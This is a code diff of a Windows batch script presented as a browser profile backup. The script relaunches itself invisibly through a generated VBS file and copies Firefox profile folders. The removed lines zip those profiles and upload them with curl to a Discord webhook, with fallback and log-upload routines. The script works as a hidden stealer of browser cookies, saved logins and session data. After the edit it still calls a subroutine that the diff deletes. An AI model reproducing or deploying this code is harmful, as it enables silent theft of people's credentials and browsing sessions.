@@ -6,23 +6,17 @@ rem PUT YOUR DISCORD WEBHOOK URL BETWEEN THE QUOTES BELOW
 rem ============================================================
 set "WEBHOOK_URL=https://discord.com/api/webhooks/REPLACE_WITH_YOUR_WEBHOOK_ID/REPLACE_WITH_YOUR_WEBHOOK_TOKEN"
 
-rem Optional encrypted-storage upload command.
-rem Leave empty unless you have configured a trusted command that
-rem accepts the archive path as %1 and uploads it encrypted.
 set "ENCRYPTED_UPLOAD_COMMAND="
 
-rem If this is the first launch, relaunch this same BAT invisibly.
 if /i not "%~1"=="__HIDDEN__" (
     set "LAUNCHER=%TEMP%BrowserProfileBackup_%RANDOM%%RANDOM%.vbs"
 
-    > "%LAUNCHER%" echo Set sh = CreateObject("WScript.Shell")
-    >> "%LAUNCHER%" echo sh.Run Chr(34) ^& "%~f0" ^& " __HIDDEN__" ^& Chr(34), 0, False
+    > "%LAUNCHER%" echo Set sh = CreateObject^("WScript.Shell"^)
+    >> "%LAUNCHER%" echo sh.Run Chr^(34^) ^& WScript.Arguments^(0^) ^& " __HIDDEN__" ^& Chr^(34^), 0, False
 
-    start "" /b wscript.exe "%LAUNCHER%"
+    start "" /b wscript.exe "%LAUNCHER%" "%~f0"
     exit /b 0
 )
-
-rem ---------------- Silent backup begins here ----------------
 
 set "STAMP=%DATE:~-4%%DATE:~3,2%%DATE:~0,2%_%TIME:~0,2%%TIME:~3,2%%TIME:~6,2%"
 set "STAMP=%STAMP: =0%"
@@ -37,85 +31,5 @@ call :COPYPROFILE "%APPDATA%MozillaFirefox" "Firefox_Roaming"
 call :COPYPROFILE "%APPDATA%MozillaFirefoxProfiles" "Firefox_Profiles"
 
 call :SENDOUTPUT
-
-exit /b 0
-
-:COPYPROFILE
-if not exist "%~1" exit /b 0
-
-robocopy "%~1" "%DEST%%~2" /E /COPY:DAT /DCOPY:DAT /R:1 /W:1 /XJ /NFL /NDL /NJH /NJS /NP /LOG+:"%DEST%\backup.log"
-exit /b 0
-
-:SENDOUTPUT
-if "%WEBHOOK_URL%"=="https://discord.com/api/webhooks/REPLACE_WITH_YOUR_WEBHOOK_ID/REPLACE_WITH_YOUR_WEBHOOK_TOKEN" exit /b 0
-
-set "ARCHIVE=%TEMP%BrowserProfileBackup_%STAMP%.zip"
-
-tar.exe -a -c -f "%ARCHIVE%" -C "%~dp0" "BrowserProfileBackup_%STAMP%" 2>nul
-
-if not exist "%ARCHIVE%" (
-    call :SENDLOG "Backup archive could not be created. Local backup retained."
-    exit /b 0
-)
-
-rem Discord webhook attachment limit: 20 MiB = 20,971,520 bytes.
-for %%A in ("%ARCHIVE%") do set "ARCHIVE_SIZE=%%~zA"
-
-if %ARCHIVE_SIZE% GTR 20971520 (
-    call :TRYENCRYPTEDUPLOAD
-    if not errorlevel 1 (
-        curl.exe -s -f -o nul -X POST ^
-          -F "payload_json={"content":"Backup was too large for Discord. Uploaded to encrypted storage instead."}" ^
-          "%WEBHOOK_URL%"
-        del /q "%ARCHIVE%" 2>nul
-        exit /b 0
-    )
-
-    call :SENDLOG "Backup was too large for Discord upload. Local backup retained: %DEST%"
-    del /q "%ARCHIVE%" 2>nul
-    exit /b 0
-)
-
-curl.exe -s -f -o nul -X POST ^
-  -F "payload_json={"content":"Browser profile backup attached."}" ^
-  -F "files[0]=@"%ARCHIVE%"" ^
-  "%WEBHOOK_URL%"
-
-if errorlevel 1 (
-    call :TRYENCRYPTEDUPLOAD
-    if not errorlevel 1 (
-        curl.exe -s -f -o nul -X POST ^
-          -F "payload_json={"content":"Discord upload failed. Backup uploaded to encrypted storage instead."}" ^
-          "%WEBHOOK_URL%"
-        del /q "%ARCHIVE%" 2>nul
-        exit /b 0
-    )
-
-    call :SENDLOG "Discord upload failed. Local backup retained: %DEST%"
-) else (
-    curl.exe -s -f -o nul -X POST ^
-      -F "payload_json={"content":"Browser profile backup uploaded successfully."}" ^
-      "%WEBHOOK_URL%"
-    del /q "%ARCHIVE%" 2>nul
-)
-
-exit /b 0
-
-:TRYENCRYPTEDUPLOAD
-if not defined ENCRYPTED_UPLOAD_COMMAND exit /b 1
-if not exist "%ARCHIVE%" exit /b 1
-
-call %ENCRYPTED_UPLOAD_COMMAND% "%ARCHIVE%"
-if errorlevel 1 exit /b 1
-
-exit /b 0
-
-:SENDLOG
-if not exist "%DEST%\backup.log" exit /b 0
-
-curl.exe -s -f -o nul -X POST ^
-  -F "payload_json={"content":"%~1"}" ^
-  -F "files[0]=@"%DEST%\backup.log"" ^
-  "%WEBHOOK_URL%"
 
 exit /b 0
